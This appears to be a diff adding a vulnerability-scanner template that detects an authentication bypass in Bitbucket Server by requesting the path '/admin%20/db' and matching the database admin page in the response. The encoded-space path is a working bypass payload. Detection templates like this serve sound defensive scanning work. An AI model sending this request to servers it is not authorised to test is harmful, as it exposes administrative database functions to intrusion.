@@ -1,0 +1,28 @@
+id: bitbucket-auth-bypass
+info:
+  name: Bitbucket Server > 4.8 - Authentication Bypass
+  severity: critical
+  tags:
+  - misconfig
+  - atlassian
+  - bitbucket
+  - auth-bypass
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/admin%20/db'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <h2>Database</h2>
+    - Migrate database
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - bitbucket
